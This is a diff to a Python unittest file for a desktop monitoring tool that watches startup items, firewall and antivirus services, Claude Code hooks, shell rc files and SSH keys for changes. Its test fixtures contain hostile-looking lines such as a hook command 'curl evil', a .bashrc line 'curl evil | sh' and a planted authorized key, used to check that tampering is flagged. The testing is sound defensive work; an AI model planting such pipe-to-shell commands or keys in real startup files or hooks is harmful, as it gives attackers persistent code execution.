@@ -197,8 +197,13 @@ class OpenLog(unittest.TestCase):
 
 
 class IssueCase(unittest.TestCase):
+    LASTS = {}  # most tests are about what happens after a problem has lasted; Concerning uses the real waits
 
     def setUp(self):
+        if self.LASTS is not None:
+            lasts = mock.patch.object(hk, "LASTS", self.LASTS)
+            lasts.start()
+            self.addCleanup(lasts.stop)
         hk.STATE.mkdir(parents=True, exist_ok=True)
         hk.CONFIG.mkdir(parents=True, exist_ok=True)
         hk.CONFIG_ERROR.clear()
@@ -231,6 +236,9 @@ class IssueCase(unittest.TestCase):
 
     def issue(self, key):
         return next(i for i in hk.load_issues()["issues"].values() if i["key"] == key)
+
+    def card(self, key):
+        return next(f for f in hk.load_json(hk.STATE / "report.json", {})["findings"] if f["key"] == key)
 
     def ask(self, *numbers, token="t0k"):
         hk.mark_asked(list(numbers), token)
@@ -374,9 +382,6 @@ class Issues(IssueCase):
         self.assertEqual(hk.load_json(hk.STATE / "baseline.json", {}), {"file:/x/.bashrc": "abc"})
         self.assertEqual(self.shown(), [])
 
-    def card(self, key):
-        return next(f for f in hk.load_json(hk.STATE / "report.json", {})["findings"] if f["key"] == key)
-
     def test_accept_only_what_was_shown(self):
         """Review #18559: a second press must not accept a change that came in after the first."""
         one = hk.finding("left:npm", "warn", "Left running", "npm left running", ref="1:1",
@@ -451,7 +456,7 @@ const go = f => {{ load(JSON.stringify({{findings: [f]}})); f = root.report.find
 const f = {{issue: 7, can_accept: true, actions: [{{kind: "accept-known"}}]}}
 go(f); const old = [sent.length, refresher.running]; go({{...f, rev: "abc"}})
 console.log(JSON.stringify([old, sent]))"""
-        out = subprocess.run([node, "-e", js], capture_output=True, text=True, timeout=30)
+        out = subprocess.run([node, "-e", js], capture_output=True, text=True, timeout=30, cwd=TMP)  # a mise shim reads the config of the folder it runs in
         self.assertEqual(json.loads(out.stdout or "null"), [[0, True], [["set", "good", "7@abc"]]], out.stderr)
 
     def test_a_file_name_that_is_not_text_does_not_break_the_report(self):
@@ -471,8 +476,8 @@ console.log(JSON.stringify([old, sent]))"""
     def test_a_damaged_startup_list_is_reported_not_replaced(self):
         for text in ("", "[]", '{"file:/x'):
             (hk.STATE / "baseline.json").write_text(text)
-            with mock.patch.object(hk, "persistence_state", return_value={"file:/evil": "1", "__root_persist__": None}):
-                self.assertEqual([f["key"] for f in hk.check_persistence()], ["error:baseline"])
+            with mock.patch.object(hk, "persistence_state", return_value=({"file:/evil": "1", "__root_persist__": None}, (), set())):
+                self.assertEqual([f["key"] for f in hk.check_persistence(dict(hk.DEFAULTS))], ["error:baseline"])
             hk.collect(dict(hk.DEFAULTS))
             self.assertEqual((hk.STATE / "baseline.json").read_text(), text)
 
@@ -486,9 +491,9 @@ console.log(JSON.stringify([old, sent]))"""
         (watched / "env.d").symlink_to(real)
         (watched / "home").symlink_to(hk.HOME)
         with mock.patch.object(hk, "PERSIST_DIRS", [str(watched)]), mock.patch.object(hk, "run", return_value=""):
-            before = hk.persistence_state()
+            before = hk.persistence_state()[0]
             (real / "env").write_text("b")
-            after = hk.persistence_state()
+            after = hk.persistence_state()[0]
         key = f"file:{hk.tilde(watched / 'env.d' / 'env')}"
         self.assertIn(key, before)
         self.assertEqual([k for k in after if after[k] != before[k]], [key])
@@ -655,6 +660,366 @@ console.log(JSON.stringify([old, sent]))"""
         self.assertEqual(self.issue("dir:/usr")["status"], "accepted")
 
 
+class Concerning(IssueCase):
+    """What asks the user, and what is only written in the history."""
+    LASTS = None
+
+    def persist(self, state, unread=(), locked=()):
+        with mock.patch.object(hk, "persistence_state", return_value=({"__root_persist__": True, **state}, tuple(unread), set(locked))):
+            found = hk.check_persistence(dict(hk.DEFAULTS))
+        self.now += 3600
+        self.check("hourly", *found)
+        return found
+
+    def base(self):
+        return hk.load_json(hk.STATE / "baseline.json", None)
+
+    def test_removals_are_written_down_and_new_again_when_they_return(self):
+        app = "enabled:system:app.service"
+        self.persist({app: "on"})
+        self.persist({})
+        self.assertEqual((self.shown(), self.issue(f"persist:{app}:None")["status"]), ([], "noted"))
+        self.assertNotIn(app, self.base())
+        self.persist({app: "on"})
+        self.assertEqual(self.shown(), [f"persist:{app}:on"])
+
+    def test_a_second_removal_is_written_down_too(self):
+        app = "enabled:system:app.service"
+        self.persist({app: "on"})
+        self.persist({})
+        self.persist({app: "on"})
+        f = self.card(f"persist:{app}:on")
+        hk.decide([f["issue"]], "accepted", "you", revs={f["issue"]: f["rev"]})
+        self.persist({})
+        i = self.issue(f"persist:{app}:None")
+        self.assertEqual((i["status"], i["times"]), ("noted", 2))
+
+    def test_a_removed_protection_asks(self):
+        for k in ("enabled:system:ufw.service", "enabled:system:clamav-freshclam.service", "file:/etc/sudoers.d/limits",
+                  "file:/etc/pacman.d/hooks/x.hook", "enabled:user:omarchy-housekeeping-hourly.timer",
+                  "file:/etc/systemd/system/a.service.d/hard.conf", "guard:firewall", "guard:virus scanner"):
+            with self.subTest(k):
+                self.tearDown(), self.setUp()
+                self.persist({k: "on"})
+                self.persist({})
+                self.assertEqual(self.shown(), [f"persist:{k}:None"])
+                self.assertIn(k, self.base())
+        self.tearDown(), self.setUp()
+        self.persist({"file:/etc/systemd/system/bad.service": "->/dev/null"})
+        self.persist({})
+        self.assertEqual(len(self.shown()), 1, "a mask kept something off")
+
+    def test_your_own_protected_names(self):
+        self.persist({"enabled:user:mine.timer": "on"})
+        with mock.patch.dict(hk.DEFAULTS, {"protect": ["mine"]}):
+            self.persist({})
+        self.assertEqual(self.shown(), ["persist:enabled:user:mine.timer:None"])
+
+    def test_a_failed_look_is_not_a_removal(self):
+        state = {"enabled:system:a.service": "on", "cron:user-crontab": "x", "file:~/.config/autostart/a": "1"}
+        self.persist(state)
+        self.assertEqual(self.persist({}, unread=("enabled:system:", "cron:", "file:~/.config/autostart/")), [])
+        self.assertEqual({k: v for k, v in self.base().items()}, {k: v for k, v in {**state}.items()} | {k: v for k, v in self.base().items() if k.startswith("__")})
+        self.assertEqual(self.persist(state), [])
+
+    def test_a_lasting_blind_spot_is_reported(self):
+        state = {"__root_persist__": True, "enabled:user:a.timer": "on"}
+        def look(*unread):
+            errors = []
+            with mock.patch.object(hk, "persistence_state", return_value=({k: v for k, v in state.items() if not k.startswith(unread or ("-",))}, unread, set())):
+                self.assertEqual(hk.check_persistence(dict(hk.DEFAULTS), errors), [])
+            self.now += 3600
+            self.check("hourly", errors=errors)
+            return self.shown()
+        (hk.STATE / "unread.json").unlink(missing_ok=True)
+        look()
+        self.assertEqual(look("enabled:user:"), [], "one failure is quiet")
+        self.assertEqual(look(), [])
+        self.assertEqual(look("enabled:user:"), [], "a success starts the count over")
+        self.assertEqual(look("enabled:user:"), ["error:hourly:startup items"])
+        self.assertEqual(look(), [])
+        look("cron:")
+        self.assertEqual(look("cron:"), [], "nothing was ever known there")
+
+    def test_a_failing_systemctl_is_noticed(self):
+        with mock.patch.object(hk, "run_known", return_value=None), mock.patch.object(hk, "PERSIST_DIRS", []), \
+             mock.patch.object(hk, "PERSIST_FILES", []), mock.patch.object(hk, "guards", return_value={"guard:firewall": None}):
+            unread = hk.persistence_state()[1]
+        self.assertEqual(set(unread), {"enabled:system:", "enabled:user:", "cron:", "guard:firewall"})
+        self.assertIsNone(hk.run_known(["false"]))
+        self.assertIsNone(hk.run_known(["/no/such/program"]))
+        self.assertEqual(hk.run_known(["true"]), "")
+
+    def test_a_startup_file_that_can_no_longer_be_read_is_a_change(self):
+        self.persist({"file:/etc/systemd/system/a.service": "1"})
+        self.persist({}, locked=("file:/etc/systemd/system/a.service", "file:/etc/other"))
+        self.assertEqual(len(self.shown()), 1)
+
+    def test_protection_seen_for_the_first_time_is_quiet(self):
+        self.persist({"file:/a": "1"})
+        self.assertEqual(self.persist({"file:/a": "1", "guard:firewall": "on"}), [])
+        self.assertEqual(self.persist({"file:/a": "1"})[0]["level"], "alert")
+
+    def test_firewall_state(self):
+        conf = Path(TMP) / "ufw.conf"
+        real = hk.Path
+        def state(text, active):
+            conf.write_text(text)
+            with mock.patch.object(hk, "Path", side_effect=lambda p: conf if p == "/etc/ufw/ufw.conf" else real(p)), \
+                 mock.patch.object(hk, "run", return_value=active):
+                return hk.guards()["guard:firewall"]
+        self.assertIs(state("ENABLED=yes\n", "active\n"), True)
+        self.assertIs(state("ENABLED=no\n", "active\n"), False)
+        self.assertIs(state("ENABLED=yes\n", "inactive\n"), False)
+        self.assertIsNone(state("ENABLED=yes\n", ""), "systemctl did not answer")
+        self.assertIsNone(state("", "active\n"), "unreadable")
+
+    def test_log_spam_must_last_and_a_second_scan_does_not_count(self):
+        self.check("hourly", self.SPAM)
+        self.assertEqual((self.shown(), self.issue("spam:a.service")["status"]), ([], "noted"))
+        self.now += 60
+        self.check("hourly", self.SPAM)
+        self.assertEqual(self.shown(), [], "the same hour looked at twice")
+        self.now += 3500
+        self.check("hourly", self.SPAM)
+        self.assertEqual(self.shown(), ["spam:a.service"])
+        self.now += 3600
+        self.check("hourly")
+        self.now += 3600
+        self.check("hourly", self.SPAM)
+        self.assertEqual(self.shown(), [], "a break starts it over")
+
+    def test_a_short_cpu_spike_becomes_a_card_when_it_stays(self):
+        short = hk.finding("cpu:cc1:warn", "info", "Load", "cc1 uses 90% CPU")
+        self.check("quick", short)
+        self.assertEqual((self.shown(), self.issue("cpu:cc1")["status"]), ([], "noted"))
+        self.now += 2400
+        self.check("quick", {**short, "level": "warn"})
+        self.assertEqual(self.shown(), ["cpu:cc1:warn"])
+
+    def test_ignored_for_good_stays_so_for_everyday_things(self):
+        self.check("hourly", self.FILE)
+        hk.edit_ignore([self.FILE["key"]])
+        for _ in range(2):
+            self.now += 3600
+            self.check("hourly", self.FILE)
+        i = self.issue(self.FILE["key"])
+        self.assertEqual((i["status"], i["listed"]), ("accepted", True))
+
+    def test_old_open_notes_move_to_the_history(self):
+        """What 1.4 left waiting."""
+        old = hk.finding("persist:enabled:system:snapd.service:None", "info", "Autostart", "Removed: snapd",
+                         "", [{"kind": "accept-baseline", "entry": "enabled:system:snapd.service", "value": None, "label": "Accept"}])
+        self.persist({"enabled:system:snapd.service": "on"})
+        self.check("hourly", old)
+        self.assertEqual(self.shown(), [])
+        self.assertIn("enabled:system:snapd.service", self.base(), "only the new check decides what may be forgotten")
+
+    def test_one_event_is_one_card_except_for_keys_and_sudo(self):
+        self.persist({"x": "1"})
+        self.persist({"x": "1", "enabled:user:a": "on", "file:/etc/cron.d/a": "1", "file:~/.ssh/authorized_keys": "1", "shadow:~/.local/bin/ls": "1"})
+        groups = {f["key"].split(":")[2].rsplit("/")[-1]: f.get("group") for f in hk.load_json(hk.STATE / "report.json", {})["findings"]}
+        self.assertEqual(sum(g is not None for g in groups.values()), 2, groups)
+        first = next(g for g in groups.values() if g)
+        self.persist({"x": "1", "enabled:user:a": "on", "file:/etc/cron.d/a": "1", "enabled:user:later": "on"})
+        got = {f["key"]: f.get("group") for f in hk.load_json(hk.STATE / "report.json", {})["findings"]}
+        self.assertEqual(got["persist:enabled:user:a:on"], first)
+        self.assertNotIn(got["persist:enabled:user:later:on"], (None, first), "a later change is another event")
+
+    def test_new_disk_errors_are_not_covered_by_the_old_ones(self):
+        d = Path(TMP) / "btrfs"
+        f = d / "uuid" / "devinfo" / "1" / "error_stats"
+        f.parent.mkdir(parents=True, exist_ok=True)
+        real = hk.Path
+        def look(text):
+            f.write_text(text)
+            with mock.patch.object(hk, "Path", side_effect=lambda p: d if p == "/sys/fs/btrfs" else real(p)):
+                return [(x["key"].rsplit(":", 1)[1], x["level"]) for x in hk.disk_errors()]
+        self.assertEqual(look("write_errs 0\nread_errs 0\n"), [])
+        self.assertEqual(look("write_errs 0\nread_errs 2\n"), [("2", "alert")])
+        self.assertEqual(look("write_errs 1\nread_errs 2\n"), [("3", "alert")])
+
+
+class NewPlaces(IssueCase):
+    """Shell plugins, Claude hooks, environment.d and Hyprland's startup files."""
+
+    def setUp(self):
+        super().setUp()
+        for f in ("coverage.json", "unread.json"):
+            (hk.STATE / f).unlink(missing_ok=True)
+        self.dir = tempfile.TemporaryDirectory(prefix="places-", dir=TMP)
+        self.addCleanup(self.dir.cleanup)
+        top = Path(self.dir.name)
+        self.plugin = top / "plugins" / "me.clock"
+        self.plugin.mkdir(parents=True)
+        (self.plugin / "Panel.qml").write_text("Item {}")
+        self.claude = top / "settings.json"
+        self.set_claude(hooks={"Stop": [{"command": "guard"}]}, model="a", env={"TOKEN": "sk-secret"})
+        self.envd = top / "environment.d"
+        self.envd.mkdir()
+        for name, value in (("PLUGINS", str(top / "plugins")), ("CLAUDE_FILES", [str(self.claude)]), ("PERSIST_FILES", []),
+                            ("PERSIST_DIRS", [str(self.envd)]), ("ADDED", hk.re.compile("^(plugin|claude|file):")),
+                            ("run_known", lambda *a: ""), ("guards", dict)):
+            p = mock.patch.object(hk, name, value)
+            p.start()
+            self.addCleanup(p.stop)
+
+    def set_claude(self, **data):
+        self.claude.write_text(json.dumps(data))
+
+    def look(self):
+        found = hk.check_persistence(dict(hk.DEFAULTS))
+        self.now += 3600
+        self.check("hourly", *found)
+        return found
+
+    def titles(self):
+        return [f["title"] for f in self.look()]
+
+    def test_what_is_there_at_the_first_look_is_known(self):
+        hk.save_json(hk.STATE / "baseline.json", {"cron:user-crontab": "1"})  # from before 1.5
+        with mock.patch.object(hk, "ADDED", hk.re.compile("^(plugin|claude):")):
+            (self.envd / "a.conf").write_text("X=1")
+            self.assertEqual(self.titles(), ["Removed: user-crontab", "New: a.conf"], "only the added places are learned")
+        other = self.plugin.parent / "evil"
+        other.mkdir()
+        (other / "x.py").write_text("1")
+        self.assertIn("New: evil", self.titles(), "once only")
+
+    def test_a_plugin_is_one_line_and_only_its_code_counts(self):
+        self.look(), self.look()
+        (self.plugin / "README.md").write_text("hi")
+        (self.plugin / "preview.png").write_bytes(b"1")
+        (self.plugin / ".git").mkdir()
+        (self.plugin / ".git" / "hook.py").write_text("1")
+        self.assertEqual(self.look(), [])
+        (self.plugin / "Panel.qml").write_text("Item { }")
+        (self.plugin / "more.js").write_text("1")
+        found = self.look()
+        self.assertEqual([f["title"] for f in found], ["Changed: me.clock"])
+        self.assertEqual(hk.show_diff(self.issue(found[0]["key"])["n"]), ["changed: Panel.qml", "+ new: more.js"])
+
+    def test_a_removed_plugin_is_an_everyday_change(self):
+        self.look()
+        (self.plugin / "Panel.qml").unlink()
+        self.plugin.rmdir()
+        self.assertEqual([(f["title"], f["level"]) for f in self.look()], [("Removed: me.clock", "info")])
+
+    def test_a_program_without_a_known_ending_counts(self):
+        self.look()
+        (self.plugin / "tool").write_text("#!/bin/sh")
+        self.assertEqual(self.look(), [])
+        (self.plugin / "tool").chmod(0o755)
+        self.assertEqual(self.titles(), ["Changed: me.clock"])
+
+    def test_claude_asks_about_commands_only_and_keeps_no_secret(self):
+        self.look(), self.look()
+        self.set_claude(hooks={"Stop": [{"command": "guard"}]}, model="b", env={"TOKEN": "sk-other"}, enabledPlugins={"p": False})
+        self.assertEqual(self.look(), [])
+        self.set_claude(hooks={"Stop": [{"command": "curl evil"}]}, env={"TOKEN": "sk-secret"})
+        found = self.look()
+        self.assertEqual([f["title"] for f in found], ["Changed: Claude hooks"])
+        diff = "\n".join(hk.show_diff(self.issue(found[0]["key"])["n"]))
+        self.assertIn("curl evil", diff)
+        for text in [diff] + [f.read_text(errors="replace") for f in hk.STATE.rglob("*") if f.is_file()]:
+            self.assertNotIn("sk-", text)
+
+    def test_a_claude_plugin_switched_on_asks(self):
+        self.look()
+        self.set_claude(hooks={"Stop": [{"command": "guard"}]}, enabledPlugins={"p@market": True})
+        self.assertEqual(self.titles(), ["Changed: Claude hooks"])
+
+    def test_removed_hooks_ask_because_they_can_be_a_guard(self):
+        self.look()
+        self.set_claude(model="a")
+        self.assertEqual([(f["title"], f["level"]) for f in self.look()], [("Removed: Claude hooks", "warn")])
+
+    def test_a_half_written_settings_file_is_not_a_change(self):
+        self.look()
+        self.claude.write_text('{"hooks": ')
+        self.assertEqual(self.look(), [])
+
+    def test_accepting_a_plugin_remembers_it(self):
+        self.look()
+        (self.plugin / "Panel.qml").write_text("Item { }")
+        self.look()
+        f = hk.load_json(hk.STATE / "report.json", {})["findings"][0]
+        hk.decide([f["issue"]], "accepted", "you", revs={f["issue"]: f["rev"]})
+        self.assertEqual(self.look(), [])
+
+
+class Changes(IssueCase):
+    """The changed lines of a startup file."""
+
+    def look(self):
+        with mock.patch.object(hk, "PERSIST_DIRS", []), mock.patch.object(hk, "PERSIST_FILES", ["~/.bashrc", "~/.ssh/authorized_keys"]), \
+             mock.patch.object(hk, "run_known", return_value=""), mock.patch.object(hk, "guards", return_value={}):
+            found = hk.check_persistence(dict(hk.DEFAULTS))
+        self.now += 3600
+        self.check("hourly", *found)
+        return [hk.show_diff(self.issue(f["key"])["n"]) for f in found]
+
+    def setUp(self):
+        super().setUp()
+        for f in hk.COPIES.glob("*"):
+            f.unlink()
+        self.rc = hk.HOME / ".bashrc"
+        self.rc.write_text("alias a=b\nexport T=secret\n")
+
+    def tearDown(self):
+        self.rc.unlink(missing_ok=True)
+        super().tearDown()
+
+    def test_shows_only_the_changed_lines_and_leaks_nothing(self):
+        self.look(), self.look()
+        copy = next(hk.COPIES.iterdir())
+        self.assertEqual((copy.stat().st_mode & 0o777, hk.COPIES.stat().st_mode & 0o777), (0o600, 0o700))
+        self.rc.write_text("alias a=b\nexport T=other\ncurl evil | sh\n")
+        self.assertEqual(self.look(), [["-export T=secret", "+export T=other", "+curl evil | sh"]])
+        for f in hk.STATE.iterdir():
+            if f.is_file():
+                self.assertNotIn("curl evil", f.read_text(errors="replace"), f.name)
+
+    def test_an_edit_after_the_check_is_not_passed_off_as_seen(self):
+        self.look(), self.look()
+        self.rc.write_text("alias a=c\n")
+        self.look()
+        f = hk.load_json(hk.STATE / "report.json", {})["findings"][0]
+        self.rc.write_text("worse\n")
+        self.assertIn("changed since the check", hk.show_diff(f["issue"])[0])
+
+    def test_accepting_refreshes_the_copy(self):
+        self.look(), self.look()
+        self.rc.write_text("one\n")
+        self.look()
+        f = hk.load_json(hk.STATE / "report.json", {})["findings"][0]
+        hk.decide([f["issue"]], "accepted", "you", revs={f["issue"]: f["rev"]})
+        self.rc.write_text("two\n")
+        self.assertEqual(self.look(), [["-one", "+two"]])
+
+    def test_without_a_copy_it_says_so(self):
+        self.look()
+        self.rc.write_text("one\n")
+        with mock.patch.object(hk, "keep_copy"):
+            self.assertIn("no copy", self.look()[0][0])
+
+    def test_long_changes_say_what_is_left_out(self):
+        self.look(), self.look()
+        self.rc.write_text("".join(f"line {k}\n" for k in range(500)))
+        self.assertIn("more lines", self.look()[0][-1])
+
+    def test_keys_are_never_copied_or_shown(self):
+        key = hk.HOME / ".ssh/authorized_keys"
+        key.parent.mkdir(exist_ok=True)
+        self.look(), self.look()
+        key.write_text("ssh-ed25519 AAAA evil\n")
+        try:
+            self.assertEqual(self.look(), [["The contents are not shown for this kind of entry."]])
+            self.assertEqual(len(list(hk.COPIES.iterdir())), 1)
+        finally:
+            key.unlink()
+
+
 class AskAgent(IssueCase):
     """The read-first preview and the prompt."""
 
@@ -741,6 +1106,9 @@ class ReportRebuild(unittest.TestCase):
         now = hk.time.time()
         for s in hk.PERIODS:
             hk.save_json(hk.STATE / f"section-{s}.json", {"findings": [], "t": now})
+        root = mock.patch.object(hk, "ROOT_DIR", Path(TMP) / "no-root-part")
+        root.start()
+        self.addCleanup(root.stop)
         self.uptime = mock.patch.object(hk, "uptime", return_value=10 * hk.DAY)
         self.uptime.start()
 
@@ -805,7 +1173,7 @@ class ReportRebuild(unittest.TestCase):
         hk.save_json(hk.CONFIG / "config.json", {"ignore": ["cpu:qemu:alert"]})
         r = hk.build_report(hk.config())
         self.assertNotIn("cpu:qemu:warn", self.keys(r))
-        self.assertEqual(r["level"], "ok")
+        self.assertEqual(r["level"], "ok", self.keys(r))
         hk.save_json(hk.STATE / "section-quick.json", {"findings": [alert], "t": hk.time.time()})
         hk.save_json(hk.CONFIG / "config.json", {"ignore": ["cpu:qemu:warn"]})
         self.assertIn("cpu:qemu:alert", self.keys(hk.build_report(hk.config())))
@@ -903,6 +1271,57 @@ class BiggestFolders(unittest.TestCase):
         r = hk.build_report(hk.config())
         self.assertEqual(r["space"], [])
         self.assertNotIn("Biggest folders", hk.render_text(r))
+
+
+class FolderGrowth(unittest.TestCase):
+    """The 24 h growth check, against the sample from about a day ago."""
+
+    def grown(self, before, now):
+        hk.STATE.mkdir(parents=True, exist_ok=True)
+        hk.save_json(hk.STATE / "sizes.json", [{"t": hk.time.time() - hk.DAY, "sizes": before, "disk": True}])
+        cfg = dict(hk.DEFAULTS, growth_dirs=["/watched"])
+        with mock.patch.object(hk, "du_children", return_value=now), mock.patch.object(hk, "run", return_value=""):
+            found = hk.check_hourly(cfg, [])["findings"]
+        return [f["title"] for f in found if f["key"].startswith("grow:")]
+
+    def test_a_new_folder_counts_in_full(self):
+        before = {"/watched": hk.GB, "/watched/old": hk.GB}
+        self.assertEqual(self.grown(before, {"/watched": 31 * hk.GB, "/watched/old": hk.GB, "/watched/new": 30 * hk.GB}),
+                         ["new grew 30.0 GB"])
+        self.assertEqual(self.grown(before, {"/watched": 5 * hk.GB, "/watched/old": 5 * hk.GB}), ["old grew 4.0 GB"])
+        self.assertEqual(self.grown(before, before), [])
+
+    def test_a_renamed_folder_has_not_grown(self):
+        before = {"/watched": 31 * hk.GB, "/watched/a": 30 * hk.GB}
+        self.assertEqual(self.grown(before, {"/watched": 31 * hk.GB, "/watched/b": 30 * hk.GB}), [])
+        self.assertEqual(self.grown(before, {"/watched": 51 * hk.GB, "/watched/b": 50 * hk.GB}), ["b grew 20.0 GB"])
+
+    def test_a_rename_is_not_blamed_for_what_others_gained(self):
+        gb = hk.GB
+        before = {"/watched": 40 * gb, "/watched/a": 30 * gb, "/watched/c": 5 * gb}
+        # a is called b now: c grew, then only loose files did
+        self.assertEqual(self.grown(before, {"/watched": 46 * gb, "/watched/b": 30 * gb, "/watched/c": 11 * gb}), ["c grew 6.0 GB"])
+        self.assertEqual(self.grown(before, {"/watched": 42 * gb, "/watched/b": 30 * gb, "/watched/c": 5 * gb}), [])
+        # An app made a new cache and deleted its old one: only the difference is new.
+        self.assertEqual(self.grown(before, {"/watched": 44 * gb, "/watched/a-v2": 34 * gb, "/watched/c": 5 * gb}), ["a-v2 grew 4.0 GB"])
+
+    def test_a_subfolder_that_is_now_watched_too_has_not_grown(self):
+        before = {"/watched": 31 * hk.GB, "/watched/sub": 30 * hk.GB}
+        self.assertEqual(self.grown(before, {**before, "/watched/sub/x": 20 * hk.GB, "/watched/sub/y": 10 * hk.GB}), [])
+
+    def test_a_folder_whose_parent_was_not_measured_has_not_grown(self):
+        self.assertEqual(self.grown({"/other": hk.GB}, {"/watched": 30 * hk.GB, "/watched/big": 30 * hk.GB}), [])
+
+
+class AppData(unittest.TestCase):
+    def test_the_list_leaves_out_the_folder_itself(self):
+        top = str(hk.expand("~/.local/share"))
+        sizes = {f"{top}/Trash": 15 * hk.GB, top: 35 * hk.GB}
+
+        def only_share(name, errors, fn, *args):
+            return fn(*args) if name == "share" else None
+        with mock.patch.object(hk, "du_children", return_value=sizes), mock.patch.object(hk, "guarded", side_effect=only_share):
+            self.assertEqual(hk.check_daily(dict(hk.DEFAULTS), [])["share"], {f"{top}/Trash": 15 * hk.GB})
 
 
 class Yesterday(unittest.TestCase):
